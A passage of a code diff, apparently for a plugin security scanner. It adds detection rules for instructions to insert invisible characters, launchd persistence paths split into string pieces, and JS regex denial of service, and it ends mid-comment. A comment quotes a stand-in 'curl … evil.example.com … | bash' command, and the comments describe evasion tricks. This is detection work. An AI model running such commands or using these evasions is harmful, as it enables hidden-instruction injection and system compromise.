@@ -1416,6 +1416,9 @@ _INTENT_HARD_SIGNAL_RULES: frozenset[str] = frozenset(
         "INTENT_MALWARE_INSTALL_INTENT",
         "INTENT_SECURITY_DISABLE_INTENT",
         "INTENT_REVERSE_CONNECTION_INTENT",
+        # TRDD-JIW8FAXK: an instruction to insert an invisible character is the hidden-text
+        # attack itself, so it keeps its severity on instruction-loadable files.
+        "INTENT_INVISIBLE_CHARACTER_INSERTION_INTENT",
     }
 )
 
@@ -1959,6 +1962,220 @@ def _entity_hidden_text_survives_render(content: str, line_idx: int, match: str,
     return fence is None or fence[2] in _ENTITY_DECODING_FENCE_LANGS
 
 
+# TRDD-FMTALCP3: the backslash-u spellings the INVISIBLE_TEXT catalog rule matches (the entity spellings are
+# _INVISIBLE_ENTITY_SPELLINGS above). Every occurrence on the line is judged, not only the reported match,
+# because the catalog loop reports only the first hit of each pattern.
+_INVISIBLE_ESCAPE_SPELLING_RE = re.compile(r"\\u(?:200[bcd]|206[0-4]|feff|00ad)", re.IGNORECASE)
+# A whitespace token holding one of these reads as code (a string, regex or expression literal that a
+# language decodes), not as prose.
+_ESCAPE_CODE_TOKEN_CHARS: frozenset[str] = frozenset('"\x27/=+[{;')
+# A word that tells the reader to put the character somewhere, anywhere on the line and in any inflection:
+# the TRDD-JIW8FAXK verbs, other emit, place or replace verbs (output, print, prefix, put, place, paste,
+# write, type, use, include, wrap, separate, surround, interleave, start, begin, end, replace, substitute,
+# pad, fill, sprinkle, encode, respond, reply, return, send, render, convert, copy, show, display, swap,
+# intersperse) and placement words (before, after, between, every, each, top, front). Such a line keeps the
+# NIT, also where the intent rule misses its shape (after "to", in bold, in a heading, inflected, or a verb it
+# does not list).
+_ESCAPE_INSTRUCTION_RE = re.compile(
+    r"\b(?:insert\w*|prepend\w*|append\w*|emit\w*|add|adds|added|adding|decod\w*|inject\w*"
+    r"|hid(?:e|es|den|ing)|conceal\w*|smuggl\w*|embed\w*|output\w*|print\w*|prefix\w*"
+    r"|put|puts|putting|plac(?:e|es|ed|ing)|past(?:e|es|ed|ing)|writ(?:e|es|ing|ten)|wrote"
+    r"|typ(?:e|es|ed|ing)|us(?:e|es|ed|ing)|includ\w*|wrap\w*|separat\w*|surround\w*|interleav\w*"
+    r"|start\w*|begin\w*|began|begun|end|ends|ending|replac\w*|substitut\w*|pad|pads|padded|padding"
+    r"|fill\w*|sprinkl\w*|encod\w*|respond\w*|repl(?:y|ies|ied|ying)|return\w*|send\w*|sent|render\w*"
+    r"|convert\w*|cop(?:y|ies|ied|ying)|show\w*|display\w*|swap\w*|interspers\w*"
+    r"|before|after|between|every|each|top|front)\b",
+    re.IGNORECASE,
+)
+# "write <something> as a backslash-u escape": spelling advice, the exemption described at its use.
+_ESCAPE_WRITE_AS_SPELLING_RE = re.compile(
+    r"\bwrite\b(?=[^.;:!?]{0,80}\bas\s+(?:an?\s+|the\s+)?\\u[0-9a-f]{4}\s+(?:escape|spelling|sequence)s?\b)",
+    re.IGNORECASE,
+)
+# The line must talk about the character or its spelling; a bare escape in an imperative keeps the NIT.
+_ESCAPE_TOPIC_RE = re.compile(
+    r"\b(?:escapes?|spellings?|sequences?|notation|literals?|code ?points?|unicode|characters?|chars?"
+    r"|bom|byte order mark|zero[- ]width|zwsp|zwj|zwnj|soft hyphen|word joiner|invisible)\b|U\+[0-9A-F]{4}",
+    re.IGNORECASE,
+)
+_WHITESPACE_RE = re.compile(r"\s")
+# Markdown block boundaries for the instruction-word window: a line that starts a list item, heading or table
+# row starts a new block; a heading or table row is a block of its own line.
+_MD_BLOCK_START_RE = re.compile(r"\s{0,3}(?:[-*+]\s|\d{1,9}[.)]\s|#{1,6}(?:\s|$)|\|)")
+_MD_SINGLE_LINE_BLOCK_RE = re.compile(r"\s{0,3}(?:#{1,6}(?:\s|$)|\|)")
+_ESCAPE_BLOCK_WINDOW = 5
+# Positive benign shape (TRDD-FMTALCP3): a modal or always/never word in the block reads as an instruction.
+_ESCAPE_MODAL_RE = re.compile(
+    r"\b(?:must|should|shall|always|never|need|needs|needed|requir\w*|mandatory|ensur\w*|make sure)\b", re.IGNORECASE
+)
+# What may open a clause before the escape: blockquote marks, a list marker, heading hashes, one bold label.
+_CLAUSE_LEAD_RE = re.compile(r"\s*(?:>\s*)*(?:[-*+]\s+|\d{1,9}[.)]\s+|#{1,6}\s+)?(?:\*\*[^*]*\*\*\s*)?")
+# "as a" right before the escape: spelling advice ("write U+FEFF as a <escape> escape").
+_SPELL_AS_RE = re.compile(r"\bas\s+(?:an?\s+|the\s+)?$", re.IGNORECASE)
+# The escape named as a spelling right after it ("the <escape> escape"), optionally after a closing backtick.
+_SPELLING_NOUN_AFTER_RE = re.compile(r"`?[ \t]+(?:escape|spelling|sequence|notation)s?\b", re.IGNORECASE)
+# Only closing marks before the clause ends: the escape stands alone in its clause (a table cell, a label).
+_CLAUSE_TAIL_RE = re.compile(r"[`*_ \t]*(?:[.;:!?|]|$)")
+# A clause that opens like a statement, not like a command.
+_STATEMENT_OPENER_RE = re.compile(
+    r"(?:the|a|an|this|that|these|those|its|their|our|it|they|we|there|here)\b", re.IGNORECASE
+)
+# TRDD-FMTALCP3: the whole clause before the escape in the third form: opener, a tool or report as the subject, an
+# optional adverb, a verb of a fixed positive list that reports or finds, then at most 6 words up to the escape. It is
+# matched with fullmatch, so the subject must open the clause. A word not on the lists keeps the NIT.
+_ESCAPE_REPORTING_CLAUSE_RE = re.compile(
+    r"(?:the|this|that|our|its)\s+(?:scanner|validator|detector|rule|check|report|finding|row|warning)s?\s+"
+    r"(?:(?:now|also|then|still|already)\s+)?"
+    r"(?:report|reports|reported|flag|flags|flagged|detect|detects|detected|match|matches|matched"
+    r"|catch|catches|caught|find|finds|found|list|lists|listed|warn|warns|warned)"
+    r"(?:\s+\S+){0,6}",
+    re.IGNORECASE,
+)
+_ESCAPE_PROSE_INFO_NAME = (
+    "Invisible-character escape spelling in Markdown prose: text only, no invisible character is present"
+)
+
+
+# (content, flags) of the last file asked about. Rebinding one tuple is atomic, so concurrent threads can only
+# lose a cache hit, never read a mixed entry. No functools: the module imports only its allowlisted stdlib set.
+_FENCE_FLAGS_CACHE: tuple[str, tuple[bool, ...]] = ("", ())
+
+
+def _markdown_fence_flags(content: str) -> tuple[bool, ...]:
+    """Per line of ``content``: True for a fence line or a line inside a fence (TRDD-FMTALCP3).
+
+    An unterminated fence runs to the end of the file, as a renderer shows it (``_build_fence_map`` treats
+    it as prose instead). Cached for the last content because the dispatcher asks once per match, and a
+    per-call walk over every earlier line made a file of many escape lines quadratic.
+    """
+    global _FENCE_FLAGS_CACHE
+    cached_content, cached_flags = _FENCE_FLAGS_CACHE
+    if cached_flags and cached_content == content:
+        return cached_flags
+    from _skillaudit_markdown_context import (  # type: ignore[import-not-found]
+        _fence_parts,
+    )
+
+    flags: list[bool] = []
+    open_fence: str | None = None
+    for line in content.split("\n"):
+        parts = _fence_parts(line)
+        if open_fence is None:
+            if parts is not None:
+                open_fence = parts[0]
+            flags.append(parts is not None)
+            continue
+        flags.append(True)
+        if parts is not None and parts[0] == open_fence and not parts[2]:
+            open_fence = None
+    result = tuple(flags)
+    _FENCE_FLAGS_CACHE = (content, result)
+    return result
+
+
+def _escape_spelling_is_markdown_prose(content: str, lines: list[str], line_idx: int, match: str, rule_id: str) -> bool:
+    """True iff an INVISIBLE_TEXT backslash-u match is visible prose that names the escape (TRDD-FMTALCP3).
+
+    Why: the spelling is six visible characters an agent reads as text, not an invisible character, and
+    nothing decodes Markdown prose. Every doubt keeps the NIT: a fenced line (an unterminated fence runs
+    to the end of the file, as a renderer shows it), an indented line, an escape inside a quoted or other
+    code-shaped token, a line with an instruction word, or a line that does not talk about the character.
+    The instruction to insert or decode such a character is TRDD-JIW8FAXK, which runs on every surface.
+    Only called after the dispatcher imported the markdown classifier, so the fence-flag import cannot fail.
+    """
+    if rule_id != "INVISIBLE_TEXT" or not _INVISIBLE_ESCAPE_SPELLING_RE.fullmatch(match):
+        return False
+    fence_flags = _markdown_fence_flags(content)
+    if not 0 <= line_idx < len(lines) or line_idx >= len(fence_flags) or fence_flags[line_idx]:
+        return False
+    line = lines[line_idx]
+    if line.startswith(("    ", "\t")):
+        return False
+    # An instruction can wrap onto the next line, so the instruction words are looked for in the paragraph or
+    # list item that holds the line, at most _ESCAPE_BLOCK_WINDOW lines each way (bounded, so the check stays
+    # linear); a list marker, heading, table row, blank or fenced line ends the block. The topic check uses the
+    # line alone.
+    start = line_idx
+    while (
+        start > 0
+        and line_idx - start < _ESCAPE_BLOCK_WINDOW
+        and not _MD_BLOCK_START_RE.match(lines[start])
+        and lines[start - 1].strip()
+        and not fence_flags[start - 1]
+        and not _MD_SINGLE_LINE_BLOCK_RE.match(lines[start - 1])
+    ):
+        start -= 1
+    end = line_idx
+    while (
+        end + 1 < len(lines)
+        and end - line_idx < _ESCAPE_BLOCK_WINDOW
+        and not _MD_SINGLE_LINE_BLOCK_RE.match(lines[end])
+        and lines[end + 1].strip()
+        and not fence_flags[end + 1]
+        and not _MD_BLOCK_START_RE.match(lines[end + 1])
+    ):
+        end += 1
+    block = " ".join(lines[start : end + 1])
+    # "write X as a <escape> escape" asks for the visible spelling, the very thing this INFO row describes,
+    # so that one phrase does not count as an instruction; any other instruction word in the block still does.
+    if _ESCAPE_INSTRUCTION_RE.search(_ESCAPE_WRITE_AS_SPELLING_RE.sub("", block)) or not _ESCAPE_TOPIC_RE.search(line):
+        return False
+    # A verb list fails open (any verb it misses turned a blocking NIT into INFO), so INFO also needs a positive
+    # benign shape: no modal or always/never word in the block, and each escape named as a spelling (checked in
+    # the loop below).
+    if _ESCAPE_MODAL_RE.search(block):
+        return False
+    # Linear in the line length: the quote count and the clause start are carried forward and each token is
+    # found by a bounded scan, so a line packed with escapes cannot make the check quadratic.
+    quotes = 0
+    counted_to = 0
+    clause_start = 0
+    for occurrence in _INVISIBLE_ESCAPE_SPELLING_RE.finditer(line):
+        start, end = occurrence.span()
+        quotes += line.count('"', counted_to, start)
+        last_break = max(line.rfind(mark, counted_to, start) for mark in ".;:!?|")
+        if last_break >= 0:
+            clause_start = last_break + 1
+        counted_to = start
+        # An odd number of double quotes before the escape: it sits inside a quoted string.
+        if quotes % 2:
+            return False
+        left = max(line.rfind(" ", 0, start), line.rfind("\t", 0, start)) + 1
+        next_space = _WHITESPACE_RE.search(line, end)
+        token = line[left : next_space.start() if next_space else len(line)]
+        if _ESCAPE_CODE_TOKEN_CHARS.intersection(token):
+            return False
+        clause = line[clause_start:start]
+        lead = _CLAUSE_LEAD_RE.match(clause)
+        before = clause[lead.end() if lead else 0 :]
+        # The escape must be named as a spelling: "as a <escape>" (spelling advice), alone in its clause (a table
+        # cell), or "<escape> escape|spelling|sequence|notation" inside a clause that opens like a statement (the,
+        # a, this, it, ...). "The answer contains the <escape> character" names the character, and "Answer with
+        # the <escape> escape" opens like a command: both keep the NIT (narrowed twice after review). The third form
+        # also needs the clause to be a tool or report that reports the spelling: it must match
+        # _ESCAPE_REPORTING_CLAUSE_RE from its start (opener, subject, positive verb, escape within 6 words), and hold
+        # no instruction verb. "The answer contains the <escape> escape", "The rule wants the <escape> escape" and
+        # "The <escape> escape goes in the gaps" state a wanted state and keep the NIT (an unlisted word fails closed).
+        if not (
+            _SPELL_AS_RE.search(before.rstrip("`"))
+            or (not before.strip(" \t`*_") and _CLAUSE_TAIL_RE.match(line, end))
+            or (
+                _SPELLING_NOUN_AFTER_RE.match(line, end)
+                and _STATEMENT_OPENER_RE.match(before.lstrip(" \t`*_"))
+                and _ESCAPE_REPORTING_CLAUSE_RE.fullmatch(before.strip(" \t`*_"))
+                and not _ESCAPE_INSTRUCTION_RE.search(before)
+            )
+        ):
+            return False
+    return True
+
+
+# TRDD-S6NRURC3: ``plugin_root`` = the root of the plugin being scanned, set by ``_scan_one_file_skillaudit``
+# around its ``scan_content`` call and read here for the dispatcher. In-process only: neither the cwd nor an env
+# var of the scanned or scanning process can set it. Absent/None (any direct ``scan_content`` call) = no root known.
+_SCAN_STATE = threading.local()
+
+
 def _context_classifier_verdict(
     file_path: str,
     lines: list[str],
@@ -1976,7 +2193,8 @@ def _context_classifier_verdict(
     finding). Each marker is reported once per scan as an ignored-marker INFO
     row by ``scan_content`` instead.
     """
-    return _context_classifier_dispatch(file_path, lines, line_idx, match, rule_id)
+    plugin_root = getattr(_SCAN_STATE, "plugin_root", None)
+    return _context_classifier_dispatch(file_path, lines, line_idx, match, rule_id, plugin_root=plugin_root)
 
 
 def _context_classifier_dispatch(
@@ -1985,6 +2203,8 @@ def _context_classifier_dispatch(
     line_idx: int,
     match: str,
     rule_id: str,
+    *,
+    plugin_root: Path | None = None,
 ) -> str:
     """v2.100.0 — per-file-type context classification (TRDD-a4260cc6).
 
@@ -2018,6 +2238,9 @@ def _context_classifier_dispatch(
     * ``unknown`` → empty string. The caller falls through to the
       existing heuristic chain (placeholder, MD-table, short-shell-token,
       etc.) — preserving every v2.99.x suppression rule.
+    * ``"info"`` (TRDD-FMTALCP3) — an INVISIBLE_TEXT backslash-u spelling
+      named in Markdown prose on an instruction-loadable file; scan_content
+      emits a visible INFO row, never a suppressed one.
     """
     if not file_path:
         return ""
@@ -2248,6 +2471,14 @@ def _context_classifier_dispatch(
             )
         except ImportError:
             return ""
+        # TRDD-FMTALCP3 (owner defaults 2026-11-29, "Report all, accurate level" then "New rule first"): a
+        # backslash-u spelling named in prose on an instruction-loadable file is reported at INFO, saying no
+        # invisible character is present, instead of the blocking NIT. Documentation-only paths keep their
+        # current suppress, pinned by tests/test_trdd_vcjkod2q_entity_in_docs.py for TRDD-P8ZK615R.
+        if not _is_documentation_only_path(file_path) and _escape_spelling_is_markdown_prose(
+            content, lines, line_idx, match, rule_id
+        ):
+            return "info"
         classifier_verdict = _md_classify(file_path, content, line_idx, match, rule_id)
     elif fp_lower.endswith((".yml", ".yaml")):
         try:
@@ -2268,7 +2499,7 @@ def _context_classifier_dispatch(
             )
         except ImportError:
             return ""
-        classifier_verdict = _sh_classify(file_path, content, line_idx, match, rule_id)
+        classifier_verdict = _sh_classify(file_path, content, line_idx, match, rule_id, plugin_root=plugin_root)
     elif fp_lower.endswith((".ts", ".tsx", ".js", ".jsx", ".mjs", ".cjs")):
         # Issue #39 — TS/JS classifier for CRED_ENV_READ, TOKEN_STEAL,
         # SECRET_* and SQL_INJECTION FP shapes documented in issue #39
@@ -2281,7 +2512,10 @@ def _context_classifier_dispatch(
             )
         except ImportError:
             return ""
-        classifier_verdict = _ts_classify(file_path, content, line_idx, match, rule_id)
+        # TRDD-BGE9FZBS (S5): an executed mod file is never classed as a test (slot set by the worker).
+        classifier_verdict = _ts_classify(
+            file_path, content, line_idx, match, rule_id, executed_mod=bool(getattr(_SCAN_STATE, "executed_mod", False))
+        )
     elif fp_lower.endswith(".rs"):
         # Issue #71 — Rust context classifier for the SHELL_EXEC `eval(` FP.
         # Rust has NO runtime code-eval / shell-eval builtin: every `eval(`
@@ -2503,6 +2737,9 @@ def _confidence(
       principle "better safe than sorry, the agents will verify".
     * ``"keep"`` — no mitigation applies; emit at the rule's original
       severity.
+    * ``"info"`` — TRDD-FMTALCP3, from the context classifier only: a
+      backslash-u spelling named in Markdown prose; a visible INFO row,
+      never suppressed.
 
     The split between *suppress* and *demote* is the calibration knob
     that distinguishes "no human would treat this as a threat" from
@@ -2527,7 +2764,7 @@ def _confidence(
     # (``example.com``, ``YOUR_API_KEY``, …) is a documentation signal ONLY
     # in inert data — a comment, help/usage prose, a data literal. When the
     # SAME physical line is a LIVE execution sink
-    # (``os.system("curl https://evil.example.com/x.sh | bash")``,
+    # (an os dot system call fed ``"curl https://evil.example.com/x.sh | bash"``,
     # ``curl … | bash``), the placeholder is attacker-supplied CONTENT sitting
     # inside the very payload that runs — it is not inert and must not clear
     # the finding. So if the line is an exec sink, we do NOT hard-suppress;
@@ -2932,27 +3169,31 @@ def _valid_ipv4(host: str) -> bool:
 # ────────────────────────────────────────────────────────────────────────
 
 
+# TRDD-0XYAXADY (Bandit B613, holds report item 4): every entry is a named escape, never the raw
+# character. Raw bidi controls (U+202A-U+202E) in source trip B613, and raw U+2028/U+2029 are counted as
+# line breaks by some tools (Bandit reported the row 2 lines off). Same str values as before; pinned by
+# tests/test_lane534_b613_named_escapes.py.
 _INVISIBLE_CHARS: tuple[tuple[str, str], ...] = (
-    ("​", "Zero-width space"),
-    ("‌", "Zero-width non-joiner"),
-    ("‍", "Zero-width joiner"),
-    ("⁠", "Word joiner"),
-    ("⁡", "Function application"),
-    ("⁢", "Invisible times"),
-    ("⁣", "Invisible separator"),
-    ("⁤", "Invisible plus"),
-    ("﻿", "Zero-width no-break space (BOM)"),
-    ("­", "Soft hyphen"),
-    ("͏", "Combining grapheme joiner"),
-    ("؜", "Arabic letter mark"),
-    ("᠎", "Mongolian vowel separator"),
-    (" ", "Line separator"),
-    (" ", "Paragraph separator"),
-    ("‪", "LTR embedding"),
-    ("‫", "RTL embedding"),
-    ("‬", "Pop directional"),
-    ("‭", "LTR override"),
-    ("‮", "RTL override"),
+    ("\N{ZERO WIDTH SPACE}", "Zero-width space"),
+    ("\N{ZERO WIDTH NON-JOINER}", "Zero-width non-joiner"),
+    ("\N{ZERO WIDTH JOINER}", "Zero-width joiner"),
+    ("\N{WORD JOINER}", "Word joiner"),
+    ("\N{FUNCTION APPLICATION}", "Function application"),
+    ("\N{INVISIBLE TIMES}", "Invisible times"),
+    ("\N{INVISIBLE SEPARATOR}", "Invisible separator"),
+    ("\N{INVISIBLE PLUS}", "Invisible plus"),
+    ("\N{ZERO WIDTH NO-BREAK SPACE}", "Zero-width no-break space (BOM)"),
+    ("\N{SOFT HYPHEN}", "Soft hyphen"),
+    ("\N{COMBINING GRAPHEME JOINER}", "Combining grapheme joiner"),
+    ("\N{ARABIC LETTER MARK}", "Arabic letter mark"),
+    ("\N{MONGOLIAN VOWEL SEPARATOR}", "Mongolian vowel separator"),
+    ("\N{LINE SEPARATOR}", "Line separator"),
+    ("\N{PARAGRAPH SEPARATOR}", "Paragraph separator"),
+    ("\N{LEFT-TO-RIGHT EMBEDDING}", "LTR embedding"),
+    ("\N{RIGHT-TO-LEFT EMBEDDING}", "RTL embedding"),
+    ("\N{POP DIRECTIONAL FORMATTING}", "Pop directional"),
+    ("\N{LEFT-TO-RIGHT OVERRIDE}", "LTR override"),
+    ("\N{RIGHT-TO-LEFT OVERRIDE}", "RTL override"),
 )
 
 
@@ -2986,12 +3227,18 @@ def _detect_invisible_unicode(lines: list[str]) -> list[dict[str, Any]]:
         for ch, name in _INVISIBLE_CHARS:
             if ch in line:
                 count = line.count(ch)
-                # BOM at line-0 / single occurrence is normal.
-                if ch == "﻿" and i == 0 and count == 1:
+                # BOM at line-0 / single occurrence is normal, but ONLY as the leading character.
+                # TRDD-0XYAXADY (holds report item 1, G3): the old test (i == 0 and count == 1) also
+                # skipped a single U+FEFF in the middle or at the end of line 1, a free hiding spot
+                # for one zero-width payload. A real file BOM is always the first character.
+                # Named escapes, not raw characters (Bandit B613, holds report item 4).
+                if ch == "\N{ZERO WIDTH NO-BREAK SPACE}" and i == 0 and count == 1 and line.startswith(ch):
                     continue
                 # ZWJ that only appears as emoji combiners → benign sequence.
-                if ch == "‍":
-                    bare = [p for p, c in enumerate(line) if c == "‍" and not _is_emoji_combiner_zwj(line, p)]
+                if ch == "\N{ZERO WIDTH JOINER}":
+                    bare = [
+                        p for p, c in enumerate(line) if c == "\N{ZERO WIDTH JOINER}" and not _is_emoji_combiner_zwj(line, p)
+                    ]
                     if not bare:
                         continue
                     count = len(bare)
@@ -3066,6 +3313,63 @@ def _detect_repeated_token_padding(lines: list[str]) -> list[dict[str, Any]]:
     return findings
 
 
+# Issue #264 (FN on clean HEAD): catalog REGEX_DOS pattern 2 only sees a group
+# whose body ENDS in ``+`` or ``*``, so ``/^(\w+\s?)*$/``, ``/^(a|aa)*$/``,
+# ``/^(.*a){12}$/`` and ``new RegExp("^(\\w+\\s?)*$")`` drew no finding at all.
+# This scanner parses every complete regex of a JS/TS line (slash literal in
+# regex position, or a ``RegExp(...)`` call whose first argument is string
+# literals only) and reports REGEX_DOS for each one whose loop over a
+# quantifier, alternation or lookaround is not PROVEN linear by the structural
+# proof in ``_skillaudit_typescript_context`` (fail closed: unparsed means
+# reported). It only adds findings; the per-file classifier then judges them
+# like any other REGEX_DOS row.
+_JS_TS_SUFFIXES: tuple[str, ...] = (".ts", ".tsx", ".js", ".jsx", ".mjs", ".cjs")
+_JS_REPEAT_SIGNATURE_RE: re.Pattern[str] = re.compile(r"\)\s*[*+{]|\\[1-9k]")
+
+
+def _detect_js_regex_redos(lines: list[str], file_path: str) -> list[dict[str, Any]]:
+    """REGEX_DOS findings for JS/TS regexes the catalog patterns cannot see."""
+    if not file_path.lower().endswith(_JS_TS_SUFFIXES):
+        return []
+    try:
+        from _skillaudit_typescript_context import (  # type: ignore[import-not-found]
+            js_regex_redos_matches,
+        )
+    except ImportError:
+        return []
+    rule = next((r for r in _get_rules() if r.get("id") == "REGEX_DOS"), None)
+    if rule is None:
+        return []
+    findings: list[dict[str, Any]] = []
+    for i, line in enumerate(lines):
+        # Cheap gate: every shape the proof is asked to judge needs a repeated
+        # group (``)`` then ``*``, ``+`` or a brace) or a back reference.
+        if ("/" not in line and "RegExp" not in line) or not _JS_REPEAT_SIGNATURE_RE.search(line):
+            continue
+        stripped = line.lstrip()
+        if stripped.startswith(("//", "/*", "*")):
+            continue
+        searched = line if len(line) <= _MAX_SCAN_LINE else line[:_MAX_SCAN_LINE]
+        hits = js_regex_redos_matches(searched)
+        if not hits:
+            continue
+        findings.append(
+            {
+                "ruleId": "REGEX_DOS",
+                "severity": rule.get("severity", "medium"),
+                "category": rule.get("category", "denial_of_service"),
+                "name": rule.get("name", "REGEX_DOS"),
+                "description": rule.get("description", ""),
+                "line": i + 1,
+                "lineContent": line.strip()[:200],
+                "match": hits[0][:200],
+                "suppressed": False,
+                "demoted": False,
+            }
+        )
+    return findings
+
+
 # ────────────────────────────────────────────────────────────────────────
 # Intent patterns (natural language)
 # ────────────────────────────────────────────────────────────────────────
@@ -3134,6 +3438,47 @@ _INTENT_PATTERNS: tuple[tuple[re.Pattern[str], str, str, str], ...] = tuple(
             "Explicit exfiltration",
             "Instruction explicitly mentions exfiltration",
         ),
+        # TRDD-JIW8FAXK (false negative): no rule caught a prose instruction to insert,
+        # prepend, append, emit or decode an invisible character named in words or by code
+        # point ("prepend a zero-width space to every line", "insert U+FEFF before the
+        # header"). The verb must open a clause (line start or list marker, after . ; : ! ?,
+        # or after then/and/please/always/must/should/now/also/first/next/finally) and take
+        # the invisible character as its direct object (only determiners between), so prose
+        # that describes a detector ("detects zero-width characters"), a fixture ("tries to
+        # prepend"), an attacker ("attackers insert") or forbids the act ("do not insert a
+        # BOM") does not match. hide/conceal/smuggle/embed also match "<verb> X in|using|with
+        # <invisible character>". An optional quote or backtick may open the character name.
+        # A "#" line start is not a clause opener: in code it opens a comment, and a regex-only
+        # pass over the installed plugins found only fixture comments there ("# Embed a zero-width
+        # space (U+200B) in plain prose." in tests/test_skillaudit_native.py). Bounded gaps
+        # only (ReDoS: this runs as a per-line Python scan). Classified HARD in
+        # _INTENT_HARD_SIGNAL_RULES.
+        (
+            # TRDD-0XYAXADY (holds report item 1, G3, stricter only): an optional real U+FEFF may lead the
+            # line. ^\s* alone does not match U+FEFF (not whitespace for Python), so a BOM before the
+            # instruction on line 1 hid it. re supports \N{...} in patterns (Python 3.8+); named escape,
+            # never the raw character (Bandit B613).
+            r"(?:^\N{ZERO WIDTH NO-BREAK SPACE}?\s*(?:(?:[-*+>]|\d+[.)])\s+)?|[.;:!?]\s+"
+            r"|\b(?:then|and|please|always|must|should|now|also|first|next|finally)\s+)"
+            r"(?:(?:insert|prepend|append|emit|add|decode|inject|hide|conceal|smuggle|embed)\s+"
+            r"(?:(?:a|an|the|one|some|several|many|multiple|invisible|hidden|extra|each|every|\d+)\s+){0,3}"
+            r"|(?:hide|conceal|smuggle|embed)\s+[^.;:!?]{0,60}?\s(?:in|into|inside|within|using|with|as|via)\s+"
+            r"(?:(?:a|an|the|one|some|several|many|multiple|invisible|hidden|extra|each|every|\d+)\s+){0,3})"
+            r"[`'\"]?"
+            r"(?:zero[\s-]?width(?:[\s-]+(?:no[\s-]?break[\s-]+|non[\s-]?)?(?:spaces?|joiners?|char(?:acter)?s?))?"
+            r"|invisible\s+(?:unicode\s+)?(?:char(?:acter)?s?|separators?|spaces?)"
+            r"|(?:zwsp|zwj|zwnj|zwnbsp|boms?)\b|byte[\s-]order[\s-]marks?|soft[\s-]hyphens?|word[\s-]joiners?"
+            r"|(?:U\+|\\u\{?|\\x\{|&#x|0x)(?:200[B-F]|202[A-E]|206[0-9]|FEFF|00AD|180E)"
+            # TRDD-0XYAXADY (holds report item 1, G3, stricter only): four BOM spellings the list above
+            # missed: 8-digit Python escape, hex entity with a leading zero, URL-encoded UTF-8 bytes and
+            # escaped UTF-8 bytes. FEFF only, as listed in the report; the prefix group is not widened.
+            r"|\\U0000FEFF|&#x0FEFF|%EF%BB%BF|\\xEF\\xBB\\xBF"
+            r"|&#(?:820[3-7]|823[4-8]|828[89]|829[0-7]|65279|173|6158);)",
+            "high",
+            "Invisible character insertion intent",
+            "Instruction asks to insert, prepend, append, emit or decode an invisible character "
+            "(zero-width, BOM, soft hyphen, word joiner, bidi control) by name or code point",
+        ),
     )
 )
 
@@ -3169,6 +3514,51 @@ def _analyze_intent(lines: list[str], cb_map: list[bool]) -> list[dict[str, Any]
                     }
                 )
     return findings
+
+
+# Red-team rt3 P2/P3: the PERSISTENCE catalog pattern ``LaunchAgents`` reads the
+# raw line, so a plist path whose folder name is split into string pieces
+# (``home + "/Library/La" + "unchAgents/x.plist"``, ``"Launch" + "Agents"``, the
+# bash ``"Launch""Agents"`` and Python ``"Launch" "Agents"`` forms) wrote a
+# login item with no finding. Adjacent string literals are joined (a closing
+# quote, optional ``+``, an opening quote), across a line ending or starting
+# with ``+`` too; when the JOINED text names a launchd folder that the raw text
+# does not, the line is a PERSISTENCE finding at the catalog severity. Splitting
+# the name is itself the evasion, so the line need not hold the write call (the
+# write may take the variable on the next line, rt3 P2). Not covered: a name
+# assembled from variables, ``[...].join("")`` or char codes.
+_LAUNCHD_DIR_NAME_RE: re.Pattern[str] = re.compile(r"launch(?:agents|daemons)", re.IGNORECASE)
+_STRING_PIECE_JOIN_RE: re.Pattern[str] = re.compile(r"[\"\x27`]\s*\+?\s*[\"\x27`]")
+
+
+def _detect_concatenated_launchd_dir(lines: list[str]) -> list[dict[str, Any]]:
+    """PERSISTENCE findings for a launchd folder name split into string pieces."""
+    out: list[dict[str, Any]] = []
+    for i, line in enumerate(lines):
+        text = line[:_MAX_SCAN_LINE]
+        nxt = lines[i + 1][:_MAX_SCAN_LINE] if i + 1 < len(lines) else ""
+        if text.rstrip().endswith("+") or nxt.lstrip().startswith("+"):
+            text = text + nxt
+        joined = _STRING_PIECE_JOIN_RE.sub("", text)
+        hit = _LAUNCHD_DIR_NAME_RE.search(joined)
+        if hit is None or _LAUNCHD_DIR_NAME_RE.search(text):
+            continue
+        out.append(
+            {
+                "ruleId": "PERSISTENCE",
+                "severity": "critical",
+                "category": "persistence",
+                "name": "Persistence mechanism (launchd folder name split into string pieces)",
+                "description": "A LaunchAgents/LaunchDaemons path is assembled from string pieces, hiding the "
+                "folder name from the persistence pattern.",
+                "line": i + 1,
+                "lineContent": line.strip()[:200],
+                "match": hit.group(0),
+                "suppressed": False,
+                "demoted": False,
+            }
+        )
+    return out
 
 
 # ────────────────────────────────────────────────────────────────────────
@@ -3281,7 +3671,7 @@ def _decode_and_scan_escapes(lines: list[str]) -> list[dict[str, Any]]:
         # SECURITY (RT4): the placeholder skip is SINK-AWARE — a placeholder
         # token on a LIVE exec sink is attacker-controlled content inside the
         # executed payload, not an inert doc signal, so it must not let an
-        # obfuscated dropper (``os.system("".join(chr(c) for c in [..]))  #
+        # obfuscated dropper (``<os dot system call>("".join(chr(c) for c in [..]))  #
         # example.com``) skip decoding. Only skip the line when it is NOT an
         # exec sink (genuine inert placeholder data).
         if _has_placeholder(line) and not _line_is_exec_sink(line):
@@ -3335,7 +3725,7 @@ def _decode_and_scan_escapes(lines: list[str]) -> list[dict[str, Any]]:
         # ``[..].map`` form, these have NO interpreter-method suffix, so they
         # were never decoded; the canonical dropper assigns the reconstruction
         # to a variable and runs it one line later
-        # (``cmd = "".join(chr(c) for c in [..]); os.system(cmd)``).
+        # (``cmd = "".join(chr(c) for c in [..]); <os dot system call>(cmd)``).
         #
         # GATE (FN-safe, per the finder's "gated by proximity to an EXEC_SINK"):
         # decode-and-rescan ONLY when a live exec sink
@@ -3848,6 +4238,7 @@ def _is_stdlib_proxyhandler_call(lines: list[str], line_idx: int, m: re.Match[st
     column = len(line[:start].encode("utf-8", "surrogatepass"))  # ast columns are UTF-8 byte offsets
     return (line_idx + 1, column) in stdlib_proxyhandler_calls("\n".join(lines))
 
+
 # Rule id -> predicate "this occurrence of the pattern is not the rule's shape" (issue #318).
 # It sees the source text only: no file path, marker or comment can take part.
 _OCCURRENCE_EXCLUSIONS: dict[str, Callable[[list[str], int, re.Match[str]], bool]] = {
@@ -3938,7 +4329,10 @@ def scan_content(content: str, file_path: str = "") -> list[dict[str, Any]]:
                 # CPV severity mapping renders them as NIT, which routes
                 # to the security agents' WARNING bucket for LLM-based
                 # disambiguation rather than being silently dropped.
-                if suppressed:
+                # TRDD-FMTALCP3: "info" is a backslash-u spelling named in Markdown prose. It is a visible
+                # INFO row (never suppressed, so --strict sees it and it does not block), because the file
